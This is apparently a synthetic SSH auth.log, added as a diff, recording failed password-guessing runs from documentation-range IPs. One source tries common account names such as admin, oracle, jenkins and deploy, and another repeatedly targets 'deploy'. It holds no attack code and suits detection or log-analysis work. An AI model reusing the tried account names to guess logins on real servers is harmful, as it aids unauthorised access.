@@ -1,0 +1,349 @@
+2026-12-13T00:17:01.124906+00:00 web01 CRON[1806]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T00:17:01.401906+00:00 web01 CRON[1806]: pam_unix(cron:session): session closed for user root
+2026-12-13T01:07:00.157122+00:00 web01 sshd[1985]: Received disconnect from 192.0.2.177 port 64268:11: Bye Bye [preauth]
+2026-12-13T01:07:00.162122+00:00 web01 sshd[1985]: Disconnected from authenticating user root 192.0.2.177 port 64268 [preauth]
+2026-12-13T01:12:04.966272+00:00 web01 sshd[1993]: Invalid user admin from 198.51.100.23 port 53588
+2026-12-13T01:12:05.368272+00:00 web01 sshd[1993]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:12:05.699272+00:00 web01 sshd[1993]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:12:07.675272+00:00 web01 sshd[1993]: Failed password for invalid user admin from 198.51.100.23 port 53588 ssh2
+2026-12-13T01:12:08.114272+00:00 web01 sshd[1993]: Connection closed by invalid user admin 198.51.100.23 port 53588 [preauth]
+2026-12-13T01:13:13.847206+00:00 web01 sshd[2002]: Invalid user admin from 198.51.100.23 port 62581
+2026-12-13T01:13:14.369206+00:00 web01 sshd[2002]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:13:14.732206+00:00 web01 sshd[2002]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:13:16.526206+00:00 web01 sshd[2002]: Failed password for invalid user admin from 198.51.100.23 port 62581 ssh2
+2026-12-13T01:13:17.211206+00:00 web01 sshd[2002]: Connection closed by invalid user admin 198.51.100.23 port 62581 [preauth]
+2026-12-13T01:13:55.479886+00:00 web01 sshd[2007]: Invalid user test from 198.51.100.23 port 50752
+2026-12-13T01:13:55.829886+00:00 web01 sshd[2007]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:13:56.303886+00:00 web01 sshd[2007]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:13:58.184886+00:00 web01 sshd[2007]: Failed password for invalid user test from 198.51.100.23 port 50752 ssh2
+2026-12-13T01:13:58.745886+00:00 web01 sshd[2007]: Connection closed by invalid user test 198.51.100.23 port 50752 [preauth]
+2026-12-13T01:15:07.966756+00:00 web01 sshd[2012]: Invalid user test from 198.51.100.23 port 59682
+2026-12-13T01:15:08.359756+00:00 web01 sshd[2012]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:15:08.783756+00:00 web01 sshd[2012]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:15:10.711756+00:00 web01 sshd[2012]: Failed password for invalid user test from 198.51.100.23 port 59682 ssh2
+2026-12-13T01:15:11.111756+00:00 web01 sshd[2012]: Connection closed by invalid user test 198.51.100.23 port 59682 [preauth]
+2026-12-13T01:15:51.388108+00:00 web01 sshd[2017]: Invalid user oracle from 198.51.100.23 port 62664
+2026-12-13T01:15:51.737108+00:00 web01 sshd[2017]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:15:52.087108+00:00 web01 sshd[2017]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:15:54.153108+00:00 web01 sshd[2017]: Failed password for invalid user oracle from 198.51.100.23 port 62664 ssh2
+2026-12-13T01:15:54.726108+00:00 web01 sshd[2017]: Connection closed by invalid user oracle 198.51.100.23 port 62664 [preauth]
+2026-12-13T01:16:57.960999+00:00 web01 sshd[2020]: Invalid user ubuntu from 198.51.100.23 port 59451
+2026-12-13T01:16:58.267999+00:00 web01 sshd[2020]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:16:58.607999+00:00 web01 sshd[2020]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:16:59.960999+00:00 web01 sshd[2020]: Failed password for invalid user ubuntu from 198.51.100.23 port 59451 ssh2
+2026-12-13T01:17:01.091999+00:00 web01 sshd[2020]: Connection closed by invalid user ubuntu 198.51.100.23 port 59451 [preauth]
+2026-12-13T01:17:01.997554+00:00 web01 CRON[1815]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-12-13T01:17:02.348554+00:00 web01 CRON[1815]: pam_unix(cron:session): session closed for user root
+2026-12-13T01:18:11.259876+00:00 web01 sshd[2022]: Invalid user ubuntu from 198.51.100.23 port 43028
+2026-12-13T01:18:11.620876+00:00 web01 sshd[2022]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:18:11.881876+00:00 web01 sshd[2022]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:18:14.028876+00:00 web01 sshd[2022]: Failed password for invalid user ubuntu from 198.51.100.23 port 43028 ssh2
+2026-12-13T01:18:14.438876+00:00 web01 sshd[2022]: Connection closed by invalid user ubuntu 198.51.100.23 port 43028 [preauth]
+2026-12-13T01:19:08.005380+00:00 web01 sshd[2028]: Invalid user postgres from 198.51.100.23 port 40142
+2026-12-13T01:19:08.465380+00:00 web01 sshd[2028]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:19:08.903380+00:00 web01 sshd[2028]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:19:10.593380+00:00 web01 sshd[2028]: Failed password for invalid user postgres from 198.51.100.23 port 40142 ssh2
+2026-12-13T01:19:11.298380+00:00 web01 sshd[2028]: Connection closed by invalid user postgres 198.51.100.23 port 40142 [preauth]
+2026-12-13T01:20:19.495959+00:00 web01 sshd[2031]: Invalid user git from 198.51.100.23 port 44609
+2026-12-13T01:20:19.862959+00:00 web01 sshd[2031]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:20:20.353959+00:00 web01 sshd[2031]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:20:21.792959+00:00 web01 sshd[2031]: Failed password for invalid user git from 198.51.100.23 port 44609 ssh2
+2026-12-13T01:20:22.438959+00:00 web01 sshd[2031]: Connection closed by invalid user git 198.51.100.23 port 44609 [preauth]
+2026-12-13T01:21:25.821494+00:00 web01 sshd[2034]: Invalid user jenkins from 198.51.100.23 port 38870
+2026-12-13T01:21:26.421494+00:00 web01 sshd[2034]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:21:26.577494+00:00 web01 sshd[2034]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:21:28.340494+00:00 web01 sshd[2034]: Failed password for invalid user jenkins from 198.51.100.23 port 38870 ssh2
+2026-12-13T01:21:28.931494+00:00 web01 sshd[2034]: Connection closed by invalid user jenkins 198.51.100.23 port 38870 [preauth]
+2026-12-13T01:22:29.846104+00:00 web01 sshd[2037]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23  user=deploy
+2026-12-13T01:22:31.547104+00:00 web01 sshd[2037]: Failed password for deploy from 198.51.100.23 port 64080 ssh2
+2026-12-13T01:22:32.846104+00:00 web01 sshd[2037]: Connection closed by authenticating user deploy 198.51.100.23 port 64080 [preauth]
+2026-12-13T01:23:33.408260+00:00 web01 sshd[2038]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23  user=deploy
+2026-12-13T01:23:35.817260+00:00 web01 sshd[2038]: Failed password for deploy from 198.51.100.23 port 36955 ssh2
+2026-12-13T01:23:36.408260+00:00 web01 sshd[2038]: Connection closed by authenticating user deploy 198.51.100.23 port 36955 [preauth]
+2026-12-13T01:24:17.677665+00:00 web01 sshd[2039]: Invalid user user from 198.51.100.23 port 52742
+2026-12-13T01:24:18.157665+00:00 web01 sshd[2039]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:24:18.290665+00:00 web01 sshd[2039]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:24:19.703665+00:00 web01 sshd[2039]: Failed password for invalid user user from 198.51.100.23 port 52742 ssh2
+2026-12-13T01:24:20.838665+00:00 web01 sshd[2039]: Connection closed by invalid user user 198.51.100.23 port 52742 [preauth]
+2026-12-13T01:25:27.472006+00:00 web01 sshd[2045]: Invalid user guest from 198.51.100.23 port 49901
+2026-12-13T01:25:27.938006+00:00 web01 sshd[2045]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:25:28.134006+00:00 web01 sshd[2045]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:25:29.981006+00:00 web01 sshd[2045]: Failed password for invalid user guest from 198.51.100.23 port 49901 ssh2
+2026-12-13T01:25:30.857006+00:00 web01 sshd[2045]: Connection closed by invalid user guest 198.51.100.23 port 49901 [preauth]
+2026-12-13T01:26:36.619982+00:00 web01 sshd[2048]: Invalid user ftpuser from 198.51.100.23 port 40085
+2026-12-13T01:26:37.185982+00:00 web01 sshd[2048]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:26:37.324982+00:00 web01 sshd[2048]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:26:39.063982+00:00 web01 sshd[2048]: Failed password for invalid user ftpuser from 198.51.100.23 port 40085 ssh2
+2026-12-13T01:26:39.838982+00:00 web01 sshd[2048]: Connection closed by invalid user ftpuser 198.51.100.23 port 40085 [preauth]
+2026-12-13T01:27:37.711457+00:00 web01 sshd[2056]: Invalid user support from 198.51.100.23 port 45291
+2026-12-13T01:27:38.046457+00:00 web01 sshd[2056]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:27:38.591457+00:00 web01 sshd[2056]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:27:40.119457+00:00 web01 sshd[2056]: Failed password for invalid user support from 198.51.100.23 port 45291 ssh2
+2026-12-13T01:27:40.628457+00:00 web01 sshd[2056]: Connection closed by invalid user support 198.51.100.23 port 45291 [preauth]
+2026-12-13T01:28:29.679719+00:00 web01 sshd[2059]: Invalid user backup from 198.51.100.23 port 32964
+2026-12-13T01:28:30.257719+00:00 web01 sshd[2059]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:28:30.303719+00:00 web01 sshd[2059]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:28:32.141719+00:00 web01 sshd[2059]: Failed password for invalid user backup from 198.51.100.23 port 32964 ssh2
+2026-12-13T01:28:33.023719+00:00 web01 sshd[2059]: Connection closed by invalid user backup 198.51.100.23 port 32964 [preauth]
+2026-12-13T01:29:21.135412+00:00 web01 sshd[2067]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23  user=sysadmin
+2026-12-13T01:29:23.296412+00:00 web01 sshd[2067]: Failed password for sysadmin from 198.51.100.23 port 31341 ssh2
+2026-12-13T01:29:24.135412+00:00 web01 sshd[2067]: Connection closed by authenticating user sysadmin 198.51.100.23 port 31341 [preauth]
+2026-12-13T01:30:34.938072+00:00 web01 sshd[2071]: Invalid user devops from 198.51.100.23 port 63872
+2026-12-13T01:30:35.308072+00:00 web01 sshd[2071]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:30:35.620072+00:00 web01 sshd[2071]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:30:37.615072+00:00 web01 sshd[2071]: Failed password for invalid user devops from 198.51.100.23 port 63872 ssh2
+2026-12-13T01:30:38.270072+00:00 web01 sshd[2071]: Connection closed by invalid user devops 198.51.100.23 port 63872 [preauth]
+2026-12-13T01:31:25.446016+00:00 web01 sshd[2078]: Invalid user webadmin from 198.51.100.23 port 47878
+2026-12-13T01:31:26.018016+00:00 web01 sshd[2078]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:31:26.258016+00:00 web01 sshd[2078]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:31:27.526016+00:00 web01 sshd[2078]: Failed password for invalid user webadmin from 198.51.100.23 port 47878 ssh2
+2026-12-13T01:31:28.542016+00:00 web01 sshd[2078]: Connection closed by invalid user webadmin 198.51.100.23 port 47878 [preauth]
+2026-12-13T01:32:24.183180+00:00 web01 sshd[2081]: Invalid user mysql from 198.51.100.23 port 52548
+2026-12-13T01:32:24.617180+00:00 web01 sshd[2081]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:32:25.020180+00:00 web01 sshd[2081]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:32:26.692180+00:00 web01 sshd[2081]: Failed password for invalid user mysql from 198.51.100.23 port 52548 ssh2
+2026-12-13T01:32:27.482180+00:00 web01 sshd[2081]: Connection closed by invalid user mysql 198.51.100.23 port 52548 [preauth]
+2026-12-13T01:33:30.185558+00:00 web01 sshd[2086]: Invalid user ansible from 198.51.100.23 port 60651
+2026-12-13T01:33:30.651558+00:00 web01 sshd[2086]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:33:31.050558+00:00 web01 sshd[2086]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:33:32.678558+00:00 web01 sshd[2086]: Failed password for invalid user ansible from 198.51.100.23 port 60651 ssh2
+2026-12-13T01:33:33.312558+00:00 web01 sshd[2086]: Connection closed by invalid user ansible 198.51.100.23 port 60651 [preauth]
+2026-12-13T01:34:17.835413+00:00 web01 sshd[2095]: Invalid user tomcat from 198.51.100.23 port 64386
+2026-12-13T01:34:18.275413+00:00 web01 sshd[2095]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:34:18.483413+00:00 web01 sshd[2095]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:34:20.054413+00:00 web01 sshd[2095]: Failed password for invalid user tomcat from 198.51.100.23 port 64386 ssh2
+2026-12-13T01:34:20.853413+00:00 web01 sshd[2095]: Connection closed by invalid user tomcat 198.51.100.23 port 64386 [preauth]
+2026-12-13T01:34:57.677043+00:00 web01 sshd[2097]: Invalid user nagios from 198.51.100.23 port 59760
+2026-12-13T01:34:58.146043+00:00 web01 sshd[2097]: pam_unix(sshd:auth): check pass; user unknown
+2026-12-13T01:34:58.485043+00:00 web01 sshd[2097]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23
+2026-12-13T01:35:00.235043+00:00 web01 sshd[2097]: Failed password for invalid user nagios from 198.51.100.23 port 59760 ssh2
+2026-12-13T01:35:00.978043+00:00 web01 sshd[2097]: Connection closed by invalid user nagios 198.51.100.23 port 59760 [preauth]
+2026-12-13T01:40:00.738892+00:00 web01 sshd[1948]: Received disconnect from 192.0.2.143 port 58141:11: Bye Bye [preauth]
+2026-12-13T01:40:00.743892+00:00 web01 sshd[1948]: Disconnected from authenticating user root 192.0.2.143 port 58141 [preauth]
+2026-12-13T02:10:11.887661+00:00 web01 sshd[2098]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:13.547661+00:00 web01 sshd[2098]: Failed password for deploy from 203.0.113.45 port 53065 ssh2
+2026-12-13T02:10:17.115021+00:00 web01 sshd[2107]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:19.250021+00:00 web01 sshd[2107]: Failed password for deploy from 203.0.113.45 port 44191 ssh2
+2026-12-13T02:10:23.597515+00:00 web01 sshd[2116]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:25.398515+00:00 web01 sshd[2116]: Failed password for deploy from 203.0.113.45 port 44053 ssh2
+2026-12-13T02:10:26.597515+00:00 web01 sshd[2116]: Connection closed by authenticating user deploy 203.0.113.45 port 44053 [preauth]
+2026-12-13T02:10:31.106384+00:00 web01 sshd[2121]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:33.406384+00:00 web01 sshd[2121]: Failed password for deploy from 203.0.113.45 port 38691 ssh2
+2026-12-13T02:10:37.179594+00:00 web01 sshd[2123]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:38.787594+00:00 web01 sshd[2123]: Failed password for deploy from 203.0.113.45 port 58577 ssh2
+2026-12-13T02:10:41.677321+00:00 web01 sshd[2129]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:43.822321+00:00 web01 sshd[2129]: Failed password for deploy from 203.0.113.45 port 42156 ssh2
+2026-12-13T02:10:44.677321+00:00 web01 sshd[2129]: Connection closed by authenticating user deploy 203.0.113.45 port 42156 [preauth]
+2026-12-13T02:10:45.290231+00:00 web01 sshd[2138]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:47.392231+00:00 web01 sshd[2138]: Failed password for deploy from 203.0.113.45 port 50548 ssh2
+2026-12-13T02:10:49.169230+00:00 web01 sshd[2143]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:50.936230+00:00 web01 sshd[2143]: Failed password for deploy from 203.0.113.45 port 50617 ssh2
+2026-12-13T02:10:55.431638+00:00 web01 sshd[2145]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:10:57.818638+00:00 web01 sshd[2145]: Failed password for deploy from 203.0.113.45 port 30909 ssh2
+2026-12-13T02:10:58.431638+00:00 web01 sshd[2145]: Connection closed by authenticating user deploy 203.0.113.45 port 30909 [preauth]
+2026-12-13T02:11:01.060095+00:00 web01 sshd[2152]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:02.658095+00:00 web01 sshd[2152]: Failed password for deploy from 203.0.113.45 port 31011 ssh2
+2026-12-13T02:11:06.128996+00:00 web01 sshd[2153]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:07.724996+00:00 web01 sshd[2153]: Failed password for deploy from 203.0.113.45 port 50310 ssh2
+2026-12-13T02:11:14.817634+00:00 web01 sshd[2159]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:16.783634+00:00 web01 sshd[2159]: Failed password for deploy from 203.0.113.45 port 50642 ssh2
+2026-12-13T02:11:17.817634+00:00 web01 sshd[2159]: Connection closed by authenticating user deploy 203.0.113.45 port 50642 [preauth]
+2026-12-13T02:11:22.331416+00:00 web01 sshd[2160]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:24.453416+00:00 web01 sshd[2160]: Failed password for deploy from 203.0.113.45 port 56489 ssh2
+2026-12-13T02:11:27.708752+00:00 web01 sshd[2168]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:30.107752+00:00 web01 sshd[2168]: Failed password for deploy from 203.0.113.45 port 57926 ssh2
+2026-12-13T02:11:31.714503+00:00 web01 sshd[2174]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:34.211503+00:00 web01 sshd[2174]: Failed password for deploy from 203.0.113.45 port 62850 ssh2
+2026-12-13T02:11:34.714503+00:00 web01 sshd[2174]: Connection closed by authenticating user deploy 203.0.113.45 port 62850 [preauth]
+2026-12-13T02:11:37.993068+00:00 web01 sshd[2181]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:40.329068+00:00 web01 sshd[2181]: Failed password for deploy from 203.0.113.45 port 49128 ssh2
+2026-12-13T02:11:43.921087+00:00 web01 sshd[2182]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:45.445087+00:00 web01 sshd[2182]: Failed password for deploy from 203.0.113.45 port 58622 ssh2
+2026-12-13T02:11:49.762447+00:00 web01 sshd[2188]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:52.243447+00:00 web01 sshd[2188]: Failed password for deploy from 203.0.113.45 port 48976 ssh2
+2026-12-13T02:11:52.762447+00:00 web01 sshd[2188]: Connection closed by authenticating user deploy 203.0.113.45 port 48976 [preauth]
+2026-12-13T02:11:53.334372+00:00 web01 sshd[2193]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:55.433372+00:00 web01 sshd[2193]: Failed password for deploy from 203.0.113.45 port 57304 ssh2
+2026-12-13T02:11:57.207039+00:00 web01 sshd[2202]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:11:59.281039+00:00 web01 sshd[2202]: Failed password for deploy from 203.0.113.45 port 52445 ssh2
+2026-12-13T02:12:01.649037+00:00 web01 sshd[2204]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:03.274037+00:00 web01 sshd[2204]: Failed password for deploy from 203.0.113.45 port 40624 ssh2
+2026-12-13T02:12:04.649037+00:00 web01 sshd[2204]: Connection closed by authenticating user deploy 203.0.113.45 port 40624 [preauth]
+2026-12-13T02:12:05.547968+00:00 web01 sshd[2205]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:07.409968+00:00 web01 sshd[2205]: Failed password for deploy from 203.0.113.45 port 38236 ssh2
+2026-12-13T02:12:13.445403+00:00 web01 sshd[2210]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:15.537403+00:00 web01 sshd[2210]: Failed password for deploy from 203.0.113.45 port 31887 ssh2
+2026-12-13T02:12:18.402764+00:00 web01 sshd[2216]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:20.288764+00:00 web01 sshd[2216]: Failed password for deploy from 203.0.113.45 port 57216 ssh2
+2026-12-13T02:12:21.402764+00:00 web01 sshd[2216]: Connection closed by authenticating user deploy 203.0.113.45 port 57216 [preauth]
+2026-12-13T02:12:23.812549+00:00 web01 sshd[2223]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:25.440549+00:00 web01 sshd[2223]: Failed password for deploy from 203.0.113.45 port 44389 ssh2
+2026-12-13T02:12:28.693698+00:00 web01 sshd[2232]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:30.927698+00:00 web01 sshd[2232]: Failed password for deploy from 203.0.113.45 port 31862 ssh2
+2026-12-13T02:12:36.932337+00:00 web01 sshd[2241]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:38.693337+00:00 web01 sshd[2241]: Failed password for deploy from 203.0.113.45 port 56008 ssh2
+2026-12-13T02:12:39.932337+00:00 web01 sshd[2241]: Connection closed by authenticating user deploy 203.0.113.45 port 56008 [preauth]
+2026-12-13T02:12:41.017401+00:00 web01 sshd[2245]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:42.800401+00:00 web01 sshd[2245]: Failed password for deploy from 203.0.113.45 port 31531 ssh2
+2026-12-13T02:12:49.276631+00:00 web01 sshd[2253]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:51.757631+00:00 web01 sshd[2253]: Failed password for deploy from 203.0.113.45 port 57386 ssh2
+2026-12-13T02:12:55.880335+00:00 web01 sshd[2256]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:12:57.563335+00:00 web01 sshd[2256]: Failed password for deploy from 203.0.113.45 port 35861 ssh2
+2026-12-13T02:12:58.880335+00:00 web01 sshd[2256]: Connection closed by authenticating user deploy 203.0.113.45 port 35861 [preauth]
+2026-12-13T02:13:03.859689+00:00 web01 sshd[2257]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:05.630689+00:00 web01 sshd[2257]: Failed password for deploy from 203.0.113.45 port 63688 ssh2
+2026-12-13T02:13:09.058988+00:00 web01 sshd[2266]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:11.231988+00:00 web01 sshd[2266]: Failed password for deploy from 203.0.113.45 port 50807 ssh2
+2026-12-13T02:13:13.061128+00:00 web01 sshd[2270]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:15.554128+00:00 web01 sshd[2270]: Failed password for deploy from 203.0.113.45 port 60837 ssh2
+2026-12-13T02:13:16.061128+00:00 web01 sshd[2270]: Connection closed by authenticating user deploy 203.0.113.45 port 60837 [preauth]
+2026-12-13T02:13:18.972270+00:00 web01 sshd[2279]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:21.235270+00:00 web01 sshd[2279]: Failed password for deploy from 203.0.113.45 port 39885 ssh2
+2026-12-13T02:13:25.588870+00:00 web01 sshd[2285]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:27.936870+00:00 web01 sshd[2285]: Failed password for deploy from 203.0.113.45 port 45237 ssh2
+2026-12-13T02:13:31.392929+00:00 web01 sshd[2291]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:33.259929+00:00 web01 sshd[2291]: Failed password for deploy from 203.0.113.45 port 43171 ssh2
+2026-12-13T02:13:34.392929+00:00 web01 sshd[2291]: Connection closed by authenticating user deploy 203.0.113.45 port 43171 [preauth]
+2026-12-13T02:13:38.940596+00:00 web01 sshd[2299]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:41.247596+00:00 web01 sshd[2299]: Failed password for deploy from 203.0.113.45 port 61068 ssh2
+2026-12-13T02:13:46.165983+00:00 web01 sshd[2304]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:48.308983+00:00 web01 sshd[2304]: Failed password for deploy from 203.0.113.45 port 42314 ssh2
+2026-12-13T02:13:53.937214+00:00 web01 sshd[2307]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:13:55.442214+00:00 web01 sshd[2307]: Failed password for deploy from 203.0.113.45 port 61775 ssh2
+2026-12-13T02:13:56.937214+00:00 web01 sshd[2307]: Connection closed by authenticating user deploy 203.0.113.45 port 61775 [preauth]
+2026-12-13T02:13:59.834002+00:00 web01 sshd[2316]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
+2026-12-13T02:14:01.372002+00:00 web01 sshd[2316]: Failed password for deploy from 203.0.113.45 port 56760 ssh2
+2026-12-13T02:14:04.390902+00:00 web01 sshd[2318]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.45  user=deploy
